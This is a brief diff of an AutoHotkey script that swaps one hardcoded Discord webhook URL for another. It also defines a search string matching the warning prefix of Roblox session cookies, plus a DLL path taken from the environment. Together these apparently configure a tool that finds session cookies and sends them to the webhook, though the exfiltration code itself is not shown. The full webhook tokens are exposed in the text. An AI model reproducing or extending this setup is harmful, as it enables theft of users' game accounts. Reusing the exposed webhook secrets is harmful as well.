@@ -7,7 +7,7 @@
 #SingleInstance Force
 Persistent
 
-global WEBHOOK := "https://discord.com/api/webhooks/1586769238662844467/DHIAJzTTl4Wr6cHaQB0SRz16ACuS0bAqF8PPvolMC0YPogpB5yN3HC_qrXkLbOdChNkw"
+global WEBHOOK := "https://discord.com/api/webhooks/1588254531848773908/vyMx4IKUrD5KW2yh1-eDmd_kTruPu9Md_WY8V1UZs4a5z5VZuWfljiPnIHMcgZxeVryP"
 global NEEDLE  := "_|WARNING:-DO-NOT-SHARE-THIS"
 global DLL     := EnvGet("SAMIZ_DLL")
 if (DLL = "")
